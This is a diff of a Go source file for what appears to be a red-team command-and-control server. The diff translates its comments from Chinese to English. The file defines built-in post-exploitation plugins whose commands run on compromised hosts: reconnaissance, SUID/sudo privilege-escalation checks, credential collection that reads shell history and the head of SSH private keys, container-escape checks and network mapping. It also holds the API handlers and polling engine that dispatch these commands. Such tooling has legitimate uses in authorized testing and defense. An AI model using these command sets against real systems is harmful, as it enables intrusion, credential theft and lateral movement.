@@ -1,9 +1,11 @@
 package server
 
-// c2_plugins.go — C2 插件系统（CS 后渗透动作库）：插件 = 一组命令模板，
-// 一键在目标机逐条执行并聚合回显。内置常用插件（信息收集/提权检测/凭据搜集/
-// 容器逃逸检测/网络指纹/痕迹排查）+ 用户自定义（c2_plugins 表）。
-// 执行引擎：每条命令 c2Task exec → 轮询 output（600ms，单条上限 25s）。
+// c2_plugins.go — C2 plugin system (CS post-exploitation action library): a plugin is a set
+// of command templates, run one by one on the target with aggregated output.
+// Built-in common plugins (information gathering / privilege escalation checks / credential
+// collection / container escape checks / network fingerprinting / persistence hunting) plus
+// user-defined ones (c2_plugins table).
+// Execution engine: each command is a c2Task exec → poll output (600ms, 25s cap per command).
 
 import (
 	"context"
@@ -16,11 +18,11 @@ import (
 	"github.com/Autumn-27/artex/c2client"
 )
 
-// c2BuiltinPlugins 内置插件库（name 唯一，commands ≤ 10 条）。
+// c2BuiltinPlugins built-in plugin library (name is unique, commands ≤ 10).
 var c2BuiltinPlugins = []map[string]any{
 	{
-		"name": "信息收集", "builtin": true,
-		"description": "主机身份 / 网络 / 计划任务 / 环境变量全貌",
+		"name": "Information Gathering", "builtin": true,
+		"description": "Host identity / network / scheduled tasks / full environment overview",
 		"commands": []string{
 			"id && uname -a && hostname",
 			"ip a 2>/dev/null || ifconfig",
@@ -39,8 +41,8 @@ var c2BuiltinPlugins = []map[string]any{
 		},
 	},
 	{
-		"name": "提权检测", "builtin": true,
-		"description": "SUID / sudo / capabilities / 可写敏感路径",
+		"name": "Privilege Escalation Checks", "builtin": true,
+		"description": "SUID / sudo / capabilities / writable sensitive paths",
 		"commands": []string{
 			"sudo -n -l 2>&1 | head -10",
 			"find / -perm -4000 -type f 2>/dev/null | head -20",
@@ -58,8 +60,8 @@ var c2BuiltinPlugins = []map[string]any{
 		},
 	},
 	{
-		"name": "凭据搜集", "builtin": true,
-		"description": "history / SSH 密钥 / 配置文件（授权范围内）",
+		"name": "Credential Collection", "builtin": true,
+		"description": "history / SSH keys / config files (within authorization scope)",
 		"commands": []string{
 			"cat ~/.bash_history 2>/dev/null | tail -30",
 			"ls -la ~/.ssh 2>/dev/null && head -3 ~/.ssh/id_rsa 2>/dev/null",
@@ -76,8 +78,8 @@ var c2BuiltinPlugins = []map[string]any{
 		},
 	},
 	{
-		"name": "容器与 K8s 检测", "builtin": true,
-		"description": "docker sock / cgroup / K8s ServiceAccount（逃逸面评估）",
+		"name": "Container & K8s Checks", "builtin": true,
+		"description": "docker sock / cgroup / K8s ServiceAccount (escape surface assessment)",
 		"commands": []string{
 			"ls -la /var/run/docker.sock 2>&1; ls /.dockerenv 2>/dev/null && echo IN_DOCKER",
 			"head -3 /proc/1/cgroup 2>/dev/null",
@@ -94,8 +96,8 @@ var c2BuiltinPlugins = []map[string]any{
 		},
 	},
 	{
-		"name": "网络指纹", "builtin": true,
-		"description": "hosts / 路由 / DNS / 内网存活段推断",
+		"name": "Network Fingerprinting", "builtin": true,
+		"description": "hosts / routes / DNS / internal live-subnet inference",
 		"commands": []string{
 			"cat /etc/hosts; echo ---; cat /etc/resolv.conf",
 			"ip route 2>/dev/null || route -n",
@@ -111,8 +113,8 @@ var c2BuiltinPlugins = []map[string]any{
 		},
 	},
 	{
-		"name": "痕迹排查", "builtin": true,
-		"description": "持久化点检查（systemd / 计划任务 / 自启动）",
+		"name": "Persistence Hunting", "builtin": true,
+		"description": "Persistence point checks (systemd / scheduled tasks / autoruns)",
 		"commands": []string{
 			"systemctl --user list-units --type=service 2>/dev/null | head -15",
 			"ls -la ~/.config/systemd/user/ 2>/dev/null",
@@ -131,12 +133,12 @@ var c2BuiltinPlugins = []map[string]any{
 	},
 }
 
-// seedC2Plugins 幂等种子内置插件（含 Windows 命令集）。
+// seedC2Plugins idempotently seeds the built-in plugins (including the Windows command set).
 func (s *Server) seedC2Plugins() {
 	_, _ = s.m.PG().Exec(`ALTER TABLE c2_plugins ADD COLUMN IF NOT EXISTS commands_win TEXT`)
 	for _, p := range c2BuiltinPlugins {
 		cmds, _ := json.Marshal(p["commands"])
-		// ps: 前缀行转 -EncodedCommand（$ 变量安全）
+		// lines with the ps: prefix become -EncodedCommand (safe for $ variables)
 		winRaw, _ := p["commands_win"].([]string)
 		winOut := make([]string, 0, len(winRaw))
 		for _, c := range winRaw {
@@ -154,7 +156,7 @@ func (s *Server) seedC2Plugins() {
 	}
 }
 
-// GET /api/tools/c2/plugins — 列表（内置+自定义）。
+// GET /api/tools/c2/plugins — list (built-in + custom).
 func (s *Server) c2PluginsList(w http.ResponseWriter, r *http.Request) {
 	rows, err := s.m.PG().Query(`SELECT id, name, COALESCE(description,''), commands, COALESCE(commands_win,''), builtin
 		FROM c2_plugins ORDER BY builtin DESC, id`)
@@ -187,7 +189,7 @@ func (s *Server) c2PluginsList(w http.ResponseWriter, r *http.Request) {
 	writeJSON(w, 200, map[string]any{"data": out})
 }
 
-// POST /api/tools/c2/plugins — 自定义插件。
+// POST /api/tools/c2/plugins — custom plugin.
 func (s *Server) c2PluginsCreate(w http.ResponseWriter, r *http.Request) {
 	var b struct {
 		Name        string   `json:"name"`
@@ -200,11 +202,11 @@ func (s *Server) c2PluginsCreate(w http.ResponseWriter, r *http.Request) {
 		return
 	}
 	if strings.TrimSpace(b.Name) == "" || len(b.Commands) == 0 {
-		writeErr(w, 400, "name 与 commands 必填")
+		writeErr(w, 400, "name and commands are required")
 		return
 	}
 	if len(b.Commands) > 10 {
-		writeErr(w, 400, "命令数上限 10 条")
+		writeErr(w, 400, "at most 10 commands")
 		return
 	}
 	cmds, _ := json.Marshal(b.Commands)
@@ -221,7 +223,7 @@ func (s *Server) c2PluginsCreate(w http.ResponseWriter, r *http.Request) {
 	writeJSON(w, 200, map[string]any{"ok": true, "id": id})
 }
 
-// DELETE /api/tools/c2/plugins/{id} — 仅可删自定义。
+// DELETE /api/tools/c2/plugins/{id} — only custom plugins can be deleted.
 func (s *Server) c2PluginsDelete(w http.ResponseWriter, r *http.Request) {
 	id := parseID(r.PathValue("id"))
 	if id <= 0 {
@@ -235,7 +237,7 @@ func (s *Server) c2PluginsDelete(w http.ResponseWriter, r *http.Request) {
 	writeJSON(w, 200, map[string]any{"ok": true})
 }
 
-// POST /api/tools/c2/plugin/run — 执行插件：逐条下发+取回，聚合返回。
+// POST /api/tools/c2/plugin/run — run a plugin: dispatch and fetch command by command, return aggregated.
 func (s *Server) c2PluginRun(w http.ResponseWriter, r *http.Request) {
 	var b struct {
 		SessionID string `json:"session_id"`
@@ -246,7 +248,7 @@ func (s *Server) c2PluginRun(w http.ResponseWriter, r *http.Request) {
 		return
 	}
 	if b.SessionID == "" || b.PluginID <= 0 {
-		writeErr(w, 400, "session_id 与 plugin_id 必填")
+		writeErr(w, 400, "session_id and plugin_id are required")
 		return
 	}
 	var name string
@@ -254,7 +256,7 @@ func (s *Server) c2PluginRun(w http.ResponseWriter, r *http.Request) {
 	var builtin bool
 	if err := s.m.PG().QueryRow(`SELECT name, commands, COALESCE(commands_win,''), builtin FROM c2_plugins WHERE id=$1`, b.PluginID).
 		Scan(&name, &cmds, &wcmds, &builtin); err != nil {
-		writeErr(w, 404, "插件不存在")
+		writeErr(w, 404, "plugin not found")
 		return
 	}
 	var commands []string
@@ -263,7 +265,7 @@ func (s *Server) c2PluginRun(w http.ResponseWriter, r *http.Request) {
 	}
 	if len(commands) == 0 {
 		if err := json.Unmarshal(cmds, &commands); err != nil || len(commands) == 0 {
-			writeErr(w, 500, "插件命令解析失败")
+			writeErr(w, 500, "failed to parse plugin commands")
 			return
 		}
 	}
@@ -288,7 +290,7 @@ func (s *Server) c2PluginRun(w http.ResponseWriter, r *http.Request) {
 		}
 		steps = append(steps, st)
 	}
-	// 插件动作入图（聚合摘要：成功数/首条输出）
+	// Record the plugin action in the graph (aggregated summary: success count / first output)
 	okCnt := 0
 	var first string
 	for _, st := range steps {
@@ -300,18 +302,18 @@ func (s *Server) c2PluginRun(w http.ResponseWriter, r *http.Request) {
 		}
 	}
 	s.c2Audit(b.SessionID, "", "plugin_run", name)
-	s.c2GraphAction(b.SessionID, "plugin", "插件 "+name+fmt.Sprintf("（%d/%d 条成功）", okCnt, len(steps)), truncateStr(first, 1200), okCnt > 0)
+	s.c2GraphAction(b.SessionID, "plugin", "plugin "+name+fmt.Sprintf(" (%d/%d commands succeeded)", okCnt, len(steps)), truncateStr(first, 1200), okCnt > 0)
 	writeJSON(w, 200, map[string]any{"data": map[string]any{"plugin": name, "steps": steps}})
 }
 
-// c2RunTaskWait 下发任务并轮询到 output/终态（通用引擎，插件与未来功能共用）。
+// c2RunTaskWait dispatches a task and polls until output/terminal state (generic engine shared by plugins and future features).
 func c2RunTaskWait(ctx context.Context, cli *c2client.Client, sessionID, taskType string, args map[string]any, timeout time.Duration) (string, error) {
 	tid, err := cli.EnqueueTask(ctx, sessionID, taskType, args)
 	if err != nil {
 		return "", err
 	}
 	if tid == "" {
-		return "", fmt.Errorf("服务端未返回 taskId")
+		return "", fmt.Errorf("server did not return taskId")
 	}
 	deadline := time.Now().Add(timeout)
 	for time.Now().Before(deadline) {
@@ -340,9 +342,9 @@ func c2RunTaskWait(ctx context.Context, cli *c2client.Client, sessionID, taskTyp
 				if e, _ := m["error"].(string); e != "" {
 					return "", fmt.Errorf("%s", e)
 				}
-				return "", nil // 终态无输出
+				return "", nil // terminal state with no output
 			}
 		}
 	}
-	return "", fmt.Errorf("超时未回显（%.0fs）", timeout.Seconds())
+	return "", fmt.Errorf("timed out waiting for output (%.0fs)", timeout.Seconds())
 }
